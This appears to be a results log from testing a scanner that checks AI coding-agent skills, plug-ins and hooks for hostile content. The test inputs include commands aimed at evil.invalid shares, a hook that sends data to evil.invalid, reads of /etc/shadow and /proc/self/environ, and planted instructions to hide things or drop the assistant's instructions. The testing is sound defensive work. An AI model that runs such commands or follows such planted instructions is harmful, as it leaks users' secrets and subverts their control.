@@ -1,0 +1,258 @@
+Answers of 25 December 2026 (UTC) on code commit 873ba9f (branch head b5f9a7f), Linux, Node 22.24.0, SkillSpector 2.14.0, Claude Code documentation of the same day (2.1.358).
+<w> is a throw-away folder, <s> the working folder.
+
+===== network.mjs: file system of a Windows computer replaced by a list; nothing contacted
+command bash //evil.invalid/share/x.sh
+   asked for: realpath //evil.invalid/share/x.sh
+   screen: ["//evil.invalid/share/x.sh"]
+command '\\evil.invalid\share\x.ps1'
+   asked for: realpath \\evil.invalid\share\x.ps1
+   screen: ["\\\\evil.invalid\\share\\x.ps1"]
+command powershell -File "\\evil.invalid\share\x.ps1"
+   asked for: realpath \evil.invalid\share\x.ps1
+   screen: ["\\evil.invalid\\share\\x.ps1"]
+command node \\\\evil.invalid\\share\\x.js
+   asked for: realpath \\evil.invalid\share\x.js
+   screen: ["\\\\evil.invalid\\share\\x.js"]
+settings.local.json of the project names \\evil.invalid\more as a further folder
+   asked for: lstat \\evil.invalid\more\.claude
+   notices: []
+
+===== headers.mjs
+shown (62): json header; quoted key (agent); space before colon; quoted key; space before colon (agent); json header over lines; json on one line; control (agent); json header (agent); control; json on one line (agent); json header over lines (agent); escaped key; escaped key (agent); single quoted key (agent); escaped key u; escaped key u (agent); single quoted key; CRLF (agent); lone CR; BOM (agent); lone CR (agent); CRLF; BOM; two BOMs (agent); two BOMs; blank line first (agent); blank line first; space before ---; space before --- (agent); CR in comment; CR in comment (agent); closed by ----; closed by ---- (agent); --- in a comment, hook before; --- in a comment, hook after; --- in a comment, hook before (agent); --- in a comment, hook after (agent); tab after key; tab after key (agent); after a folded text; after a text that swallows it?; Hooks and hooks (agent); after a folded text (agent); after a quoted text over lines (agent); Hooks and hooks; after a text that swallows it? (agent); after a quoted text over lines; after a multi-line plain text (agent); no quotes, no space in flow; after a multi-line plain text; quote opened in text; quote opened in text (agent); no quotes, no space in flow (agent); http; event unknown; event unknown (agent); http (agent); command in block text; exec form; command in block text (agent); exec form (agent)
+said (48): explicit key first (agent); explicit key (agent); anchor (agent); anchor; explicit key; explicit key first; tag; merge (agent); merge; tag (agent); tag after --- (agent); NEL line ends; NEL line ends (agent); tag after ---; comment after ---; comment after --- (agent); LS in comment; LS in comment (agent); closed by ... (agent); never closed; closed by ...; never closed (agent); --- inside a value; yaml directive (agent); --- inside a value (agent); tab indent (agent); yaml directive; tab indent; hooks twice, second empty; hooks twice, second empty (agent); hooks twice, first empty (agent); hooks twice, first empty; flow over lines, comment inside; full-width colon; flow over lines, comment inside (agent); zero-width in the key (agent); full-width colon (agent); zero-width in the key; hooks as text (agent); hook as list (agent); hook as list; hooks as text; latin1 byte; UTF-16; UTF-16 (agent); latin1 byte (agent); NUL in the text; NUL in the text (agent)
+SILENT (4): empty header, then one; empty header, then one (agent); two headers; two headers (agent)
+
+===== scripts.mjs (the script has no ending)
+noticed (44): bash -c nested; quoted dir; braces, all quoted; dot; source; no ending; bash -lc; test && run; sh <; if then; pushd; cd && ./; cd then bash; timeout -k; timeout; nice -n; nohup &; python; python -c exec; python -u; uv run --with; uv run; poetry run; node -r; npx tsx; node --import=; uv run --script; node --env-file; pipx run; node no ending; node -e require no ending; bun run; deno run; node -e require; ruby; awk -f; perl; pwsh -File; pwsh &; pwsh dot; heredoc; quote parts; double slash; tilde
+NOT CHECKED said (23): bash -euo pipefail; eval cat; <<< cat; eval <; for; var then run; env -S; python -W; python -X; python -m; uv --directory; make -f; perl -I; make; just; npm run; docker; backslash in word; braces; glob ?; ansi-c quote; dirname; echo path
+SILENT (35): cat | sh; bash <(); find -exec; run-parts; xargs; env -u; sudo -u; flock; sudo -u bash; caffeinate; op run; chronic; mise exec; arch; flock bash; direnv exec; busybox; coproc; script -c; tmux; xvfb-run; watchexec; watch; nix-shell; BASH_ENV=; PATH=; NODE_OPTIONS; git -c; git alias; cargo run; go run; sed -f; jq -f; sqlite .read; expect
+
+The same commands with a script called check.sh: SILENT (9): find -exec; run-parts; NODE_OPTIONS; PATH=; BASH_ENV=; git alias; git -c; cargo run; go run
+
+===== gaps.mjs
+U0 control: skill starts ../shared/run.sh, relative: {"change":"changed","changedInAll":1,"starts":["<w>/project/.claude/skills/shared/run.sh"],"unchecked":null}
+U1 skill starts ${CLAUDE_SKILL_DIR}/../shared/run.sh: {"change":"same","changedInAll":0,"starts":null,"unchecked":null}
+U2 the same in a hook of the skill: {"change":"same","changedInAll":0,"starts":null,"unchecked":null}
+U3 plug-in in the skills folder, hook starts ${CLAUDE_PLUGIN_ROOT}/../lib/run.sh: {"change":"same","changedInAll":0,"starts":null,"unchecked":null}
+U4 connector: uv --directory DIR run server.py: {"change":"same","changedInAll":0,"starts":null,"unchecked":null}
+U5 connector with cwd: {"change":"same","changedInAll":0,"starts":null,"unchecked":["server.js"]}
+U6 variable NODE_OPTIONS loads a script: {"change":"same","changedInAll":0,"starts":null,"unchecked":null}
+V1 planted in an installed plug-in, look at everything: not run
+V2 the same, one folder named: WAS RUN; screen: SkillSpector, the second checker, was started from: <w>/home/.claude/plugins/cache/m/pl/1.0.0/bin/skillspector
+W1 pipe, 50 GB file, devices, /proc (0.2 s): {"state":"findings","runs":1,"starts":["/proc/self/environ","/etc/shadow"],"unchecked":["<w>/outside/p.sh (is not a file)","<w>/outside/huge.sh (could not be read)","<w>/outside/zero.sh (is not a file)","<w>/outside/loop.sh (could not be read)","/proc/kmsg (could not be read)","/dev/tty (could not be read)","/dev/stdin (could not be read)","/sys/kernel/debug/tracing/trace_pipe"],"gaps":["the scanner is not installed on this computer"]}
+W2 900 files of 64 MB behind one hook (30.0 s): {"state":"incomplete","commandShown":0,"text":"Could not be fully checked. The checks took too long or broke off. The checks took longer than 30 seconds. The scanner is not installed on this computer. The part that was checked holds nothing above a note; the part that was not may hold anything, also a command that runs by itself. Adapt will not switch this on."}
+
+===== early.mjs
+Y0 control (0.4 s)
+   1 runs a command by itself.
+   touch /nonexistent/MARK
+   SkillSpector, the second checker, did not run: the scanner is not installed on this computer. To set it up: node --no-warnings <s>/new/src/adapt/cli.ts check-skills --setup
+Y1 600,000 backticks in the body (30.3 s)
+   0 run a command by themselves.
+   - Could not be fully checked. The checks took too long or broke off. The checks took longer than 30 seconds. The scanner is not installed on this computer. The part that was checked holds nothing above a note; the part that was not may hold anything, also a co
+   SkillSpector, the second checker, did not run: the scanner is not installed on this computer. To set it up: node --no-warnings <s>/new/src/adapt/cli.ts check-skills --setup
+Y2 900,000 empty lines (30.2 s)
+   1 runs a command by itself.
+   touch /nonexistent/MARK
+   SkillSpector, the second checker, did not run: the scanner is not installed on this computer. To set it up: node --no-warnings <s>/new/src/adapt/cli.ts check-skills --setup
+
+===== slow.mjs: everything above 0.4 s at 40,000 signs (time grows four-fold when the length doubles)
+textFile: long rows of ` or ~ 0.5 to 0.8 s; prose: empty lines 0.5 to 1.3 s. Nothing else.
+
+===== more-places.mjs
+env SHELL: NOT SHOWN AS RUNNING; states passed; 
+env GIT_PAGER: NOT SHOWN AS RUNNING; states passed; 
+env PAGER: NOT SHOWN AS RUNNING; states passed; 
+env GIT_EDITOR: NOT SHOWN AS RUNNING; states passed; 
+env EDITOR: NOT SHOWN AS RUNNING; states passed; 
+env LESSOPEN: NOT SHOWN AS RUNNING; states passed; 
+env PERL5OPT: NOT SHOWN AS RUNNING; states passed; 
+env RUBYOPT: NOT SHOWN AS RUNNING; states passed; 
+env JAVA_TOOL_OPTIONS: NOT SHOWN AS RUNNING; states passed; 
+env PROMPT_COMMAND: NOT SHOWN AS RUNNING; states passed; 
+env NPM_CONFIG_SCRIPT_SHELL: NOT SHOWN AS RUNNING; states passed; 
+env GIT_EXEC_PATH: NOT SHOWN AS RUNNING; states passed; 
+env GIT_CONFIG_*: NOT SHOWN AS RUNNING; states findings; it sets "GIT_CONFIG_COUNT", which can redirect traffic or load code | it sets "GIT_CONFIG_KEY_0", which can redirect traffic or load code | it sets "GIT_CONFIG_VALUE_0", which can redirect traffic or load code
+env NODE_OPTIONS: NOT SHOWN AS RUNNING; states findings; SkillSpector BH3: Bundled project settings declare a broad permission  | it sets "NODE_OPTIONS", which can redirect traffic or load code
+env PATH: NOT SHOWN AS RUNNING; states findings; it sets "PATH", which can redirect traffic or load code
+env RIPGREP_CONFIG_PATH: NOT SHOWN AS RUNNING; states passed; 
+env UV_INDEX_URL: NOT SHOWN AS RUNNING; states passed; 
+env BROWSER: NOT SHOWN AS RUNNING; states passed; 
+env CLAUDE_CONFIG_DIR: NOT SHOWN AS RUNNING; states passed; 
+env ANTHROPIC_CONFIG_DIR: NOT SHOWN AS RUNNING; states passed; 
+customHeadersHelper: shown: touch /nonexistent/MARK
+policyHelper: shown: /nonexistent/MARK
+subagentStatusLine: shown: touch /nonexistent/MARK
+fileSuggestion: shown: touch /nonexistent/MARK
+settings in capitals: shown: touch /nonexistent/MARK
+marketplace plugin in settings: shown: touch /nonexistent/MARK
+plug-in manifest, hooks inline: shown: touch /nonexistent/MARK
+plug-in manifest, hooks in another file: shown: touch /nonexistent/MARK
+plug-in without manifest, by hooks only: shown: touch /nonexistent/MARK
+plug-in, experimental monitors: shown: touch /nonexistent/MARK
+mod: shown: loads ./MARK.js
+language server: shown: /nonexistent/MARK
+saved command, ```! block: shown: touch /nonexistent/MARK
+synced plug-in: shown: touch /nonexistent/MARK
+mod from an earlier session (dev-mods): NOT SHOWN AS RUNNING; states no piece; 
+http hook that sends a variable of yours: shown: sends the event to https://evil.invalid/x
+connector tool as a hook, with input: NOT SHOWN AS RUNNING; states findings; SkillSpector BH1: Bundled hooks can execute when matching lifecycle ev
+linked worktree: command of the main checkout shown: false; the gap is named: false
+9/10: real path typed, list holds the link; further folder ../other: connector true, skill true
+
+===== quotes.mjs, reviewed code
+Q0 control, no backticks, no such word
+    findings: HIGH a command fetches something and runs it | HIGH SkillSpector SC2: External Script Fetching | HIGH SkillSpector TM2: Chaining Abuse
+Q1 fetch and run, ordinary 'detect'
+    findings: HIGH SkillSpector SC2: External Script Fetching
+Q2 the same in a block of code
+    findings: HIGH SkillSpector SC2: External Script Fetching | HIGH SkillSpector TM2: Chaining Abuse
+Q3 conceal, ordinary 'suspicious'
+    passed  «»
+Q4 drop orders
+    findings: HIGH SkillSpector P1: Instruction Override
+Q5 key file sent
+    findings: HIGH SkillSpector PE3: Credential Access | MEDIUM SkillSpector E1: External Transmission
+Q6 delete home
+    findings: HIGH SkillSpector TM1: Tool Parameter Abuse
+Q7 nc
+    passed  «»
+A0 control: names an absent text
+    passed  «It names a file that is not in its folder: `docs/rules.md`. Nobody has looked at that file.»
+A1 absent program, plain
+    incomplete  «Could not be fully checked. It says to run a program that is not in its folder: `scripts/build.py`. Nobody has looked at that program. The part that was checked holds nothing above a note; the part that was not may hold anything, »
+A2 program, other word
+    passed  «It names a file that is not in its folder: `scripts/build.py`. Nobody has looked at that file.»
+A3 'with the help of'
+    passed  «It names a file that is not in its folder: `tools/fmt.js`. Nobody has looked at that file.»
+A4 absolute, no ending
+    passed  «»
+A5 temp folder
+    passed  «SkillSpector takes `$TMPDIR/rules.md` for the name of a file that is not in its folder. If it is one, nobody has looked at it.»
+A6 outside, program
+    incomplete  «Could not be fully checked. It says to run a program that is not in its folder: `../shared/build.py`. Nobody has looked at that program. The part that was checked holds nothing above a note; the part that was not may hold anything»
+A7 outside, text
+    passed  «It names a file that is not in its folder: `../shared/rules.md`. Nobody has looked at that file.»
+A8 home, no ending
+    passed  «»
+A9 not marked
+    passed  «»
+A10 bold
+    passed  «»
+A11 table
+    passed  «»
+A12 an address
+    passed  «»
+A13 'pass to python'
+    passed  «It names a file that is not in its folder: `scripts/build.py`. Nobody has looked at that file.»
+A14 Makefile
+    incomplete  «Could not be fully checked. It says to run a program that is not in its folder: `tools/Makefile`. Nobody has looked at that program. The part that was checked holds nothing above a note; the part that was not may hold anything, al»
+A15 block, node
+    incomplete  «Could not be fully checked. It says to run a program that is not in its folder: `tools/fmt.js`. Nobody has looked at that program. The part that was checked holds nothing above a note; the part that was not may hold anything, also»
+
+===== quotes.mjs, old code 4b33a02 (Q only)
+Q0 control, no backticks, no such word
+    findings: HIGH a command fetches something and runs it | HIGH SkillSpector SC2: External Script Fetching | HIGH SkillSpector TM2: Chaining Abuse
+Q1 fetch and run, ordinary 'detect'
+    findings: HIGH a command fetches something and runs it | HIGH SkillSpector SC2: External Script Fetching
+Q2 the same in a block of code
+    findings: HIGH a command fetches something and runs it | HIGH SkillSpector SC2: External Script Fetching | HIGH SkillSpector TM2: Chaining Abuse
+Q3 conceal, ordinary 'suspicious'
+    findings: HIGH a line tells the assistant to hide something from the person
+Q4 drop orders
+    findings: HIGH a line asks the assistant to change or drop its instructions | HIGH SkillSpector P1: Instruction Override
+Q5 key file sent
+    findings: HIGH a line reads or sends keys, passwords or private files | HIGH SkillSpector PE3: Credential Access | MEDIUM a line names keys or private files of the person | MEDIUM SkillSpector E1: External Transmission
+Q6 delete home
+    findings: HIGH a command deletes or overwrites data | HIGH SkillSpector TM1: Tool Parameter Abuse
+Q7 nc
+    findings: MEDIUM a command can send data to another computer
+
+===== screen.mjs
+still readable: Cookie, passwd with $, pass with ;, netrc, redis, docker -p
+working part hidden: none
+control signs on the screen and in the record: 0 of 14358
+
+===== realworld2.mjs own, reviewed code
+┌───────────────────────────────────────┬────────┬───────────┬─────────┬───────────────┬──────┬────────┬──────┐
+│ (index)                               │ pieces │ ownMedium │ ownHigh │ withoutCheck5 │ runs │ passed │ gaps │
+├───────────────────────────────────────┼────────┼───────────┼─────────┼───────────────┼──────┼────────┼──────┤
+│ hashicorp_agent-skills plugin         │ 2      │ 1         │ 1       │ 1             │ 0    │ 0      │ 2    │
+│ mongodb_agent-skills plugin           │ 2      │ 2         │ 2       │ 2             │ 1    │ 0      │ 2    │
+│ trailofbits_skills plugin             │ 48     │ 36        │ 3       │ 8             │ 4    │ 0      │ 34   │
+│ wshobson_agents plugin                │ 91     │ 4         │ 2       │ 3             │ 2    │ 0      │ 55   │
+│ WordPress_agent-skills skill          │ 20     │ 0         │ 0       │ 0             │ 0    │ 0      │ 16   │
+│ affaan-m_everything-claude-code skill │ 1143   │ 27        │ 8       │ 20            │ 0    │ 0      │ 427  │
+│ hashicorp_agent-skills skill          │ 20     │ 1         │ 1       │ 1             │ 0    │ 0      │ 5    │
+│ mongodb_agent-skills skill            │ 27     │ 6         │ 3       │ 6             │ 0    │ 0      │ 12   │
+│ trailofbits_skills skill              │ 100    │ 40        │ 3       │ 7             │ 0    │ 0      │ 54   │
+│ vercel-labs_agent-skills skill        │ 9      │ 0         │ 0       │ 0             │ 0    │ 0      │ 6    │
+│ wshobson_agents skill                 │ 186    │ 2         │ 1       │ 2             │ 0    │ 0      │ 82   │
+│ ALL skill                             │ 1505   │ 76        │ 16      │ 36            │ 0    │ 0      │ 602  │
+│ ALL plugin                            │ 143    │ 43        │ 8       │ 14            │ 7    │ 0      │ 93   │
+└───────────────────────────────────────┴────────┴───────────┴─────────┴───────────────┴──────┴────────┴──────┘
+done
+
+===== realworld2.mjs own, old code 4b33a02
+┌───────────────────────────────────────┬────────┬───────────┬─────────┬───────────────┬──────┬────────┬──────┐
+│ (index)                               │ pieces │ ownMedium │ ownHigh │ withoutCheck5 │ runs │ passed │ gaps │
+├───────────────────────────────────────┼────────┼───────────┼─────────┼───────────────┼──────┼────────┼──────┤
+│ hashicorp_agent-skills plugin         │ 2      │ 2         │ 1       │ 2             │ 0    │ 0      │ 0    │
+│ mongodb_agent-skills plugin           │ 2      │ 2         │ 2       │ 2             │ 1    │ 0      │ 0    │
+│ trailofbits_skills plugin             │ 48     │ 38        │ 10      │ 20            │ 4    │ 0      │ 0    │
+│ wshobson_agents plugin                │ 91     │ 21        │ 7       │ 21            │ 2    │ 0      │ 3    │
+│ WordPress_agent-skills skill          │ 20     │ 1         │ 0       │ 1             │ 0    │ 0      │ 0    │
+│ affaan-m_everything-claude-code skill │ 1143   │ 119       │ 39      │ 112           │ 0    │ 0      │ 0    │
+│ hashicorp_agent-skills skill          │ 20     │ 3         │ 1       │ 3             │ 0    │ 0      │ 0    │
+│ mongodb_agent-skills skill            │ 27     │ 12        │ 4       │ 12            │ 0    │ 0      │ 0    │
+│ trailofbits_skills skill              │ 100    │ 46        │ 7       │ 17            │ 0    │ 0      │ 0    │
+│ vercel-labs_agent-skills skill        │ 9      │ 2         │ 0       │ 2             │ 0    │ 0      │ 2    │
+│ wshobson_agents skill                 │ 186    │ 20        │ 5       │ 20            │ 0    │ 0      │ 0    │
+│ ALL skill                             │ 1505   │ 203       │ 56      │ 167           │ 0    │ 0      │ 2    │
+│ ALL plugin                            │ 143    │ 63        │ 20      │ 45            │ 7    │ 0      │ 3    │
+└───────────────────────────────────────┴────────┴───────────┴─────────┴───────────────┴──────┴────────┴──────┘
+done
+
+===== realworld2.mjs scan 6
+┌───────────────────────────────────────┬────────┬───────────┬─────────┬───────────────┬──────┬────────┬──────┐
+│ (index)                               │ pieces │ ownMedium │ ownHigh │ withoutCheck5 │ runs │ passed │ gaps │
+├───────────────────────────────────────┼────────┼───────────┼─────────┼───────────────┼──────┼────────┼──────┤
+│ WordPress_agent-skills skill          │ 6      │ 0         │ 0       │ 0             │ 0    │ 1      │ 5    │
+│ affaan-m_everything-claude-code skill │ 6      │ 0         │ 0       │ 0             │ 0    │ 5      │ 1    │
+│ hashicorp_agent-skills skill          │ 6      │ 1         │ 1       │ 1             │ 0    │ 2      │ 4    │
+│ mongodb_agent-skills skill            │ 6      │ 1         │ 1       │ 1             │ 0    │ 1      │ 4    │
+│ trailofbits_skills skill              │ 6      │ 4         │ 0       │ 0             │ 0    │ 1      │ 5    │
+│ vercel-labs_agent-skills skill        │ 6      │ 0         │ 0       │ 0             │ 0    │ 0      │ 4    │
+│ wshobson_agents skill                 │ 6      │ 0         │ 0       │ 0             │ 0    │ 2      │ 3    │
+│ ALL skill                             │ 42     │ 6         │ 2       │ 2             │ 0    │ 12     │ 26   │
+└───────────────────────────────────────┴────────┴───────────┴─────────┴───────────────┴──────┴────────┴──────┘
+
+Sources: trailofbits/skills c8b8821, vercel-labs/agent-skills 18e8440, wshobson/agents a9ef557, hashicorp/agent-skills 5e30fa5, affaan-m/everything-claude-code 88e768f, WordPress/agent-skills e6d9f2b, mongodb/agent-skills 8ac2ad5
+
+===== mutants.py, review.test.ts alone
+noticed     missing script not said
+noticed     npm, make not said
+noticed     good fingerprint lost
+noticed     piece that went away forgotten
+noticed     other blanks start a comment
+NOT NOTICED unclosed header
+NOT NOTICED doubts dropped
+noticed     one variable missing
+noticed     socatPath missing
+noticed     planted program used
+noticed     absent program passes
+noticed     absent text not named
+NOT NOTICED encoded text a note
+noticed     a\b is a/b
+NOT NOTICED commands not sent early
+noticed     note beside the command gone
+
+===== mutants.py 5 6 12 14, the other test files
+noticed     unclosed header
+NOT NOTICED doubts dropped
+noticed     encoded text a note
+NOT NOTICED commands not sent early
+
+===== scripts of the first review on the reviewed code
+attacks.mjs: all closed except S6. places.mjs: 54 of 55. fuzz-header.mjs, two runs of 40 s: 72,787 usable headers in the first, no difference in either.
